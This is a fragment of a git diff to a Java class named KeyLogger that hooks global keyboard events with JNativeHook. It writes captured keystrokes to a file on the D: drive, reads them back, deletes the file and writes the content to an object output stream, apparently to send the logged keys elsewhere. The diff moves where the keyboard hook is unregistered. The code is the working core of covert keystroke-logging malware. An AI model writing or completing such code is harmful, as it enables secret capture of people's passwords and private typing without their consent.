@@ -43,20 +43,7 @@ public class KeyLogger implements NativeKeyListener {
 	    PrintWriter printWriter  = new PrintWriter(fileWriter);
 	    printWriter.print(record);           
 	    printWriter.close();
-		if (e.getKeyCode() == NativeKeyEvent.VC_ESCAPE) {
-            		try {
-                		GlobalScreen.unregisterNativeHook();
-                	//	System.out.println(record);
-                		   		  
-              		   
-              		     record="";
-              		  
-            		} catch (NativeHookException nativeHookException) {
-                		nativeHookException.printStackTrace();
-            		}
-        	}
-		
-	}
+}
 	
 
 
@@ -97,11 +84,14 @@ public class KeyLogger implements NativeKeyListener {
 		printWriter.close();
 		//Escape();*/
 		// printWriter.close();
+		GlobalScreen.unregisterNativeHook();
+
 		Path fileName = Path.of("D:\\key.txt");
 		content = Files.readString(fileName);
 	  	System.out.println(content);
 	  	File file= new File("D:\\key.txt");
-    	        file.delete();
+    	file.delete();
+    	content="";
 		oos.writeObject(content);
 	}
 	
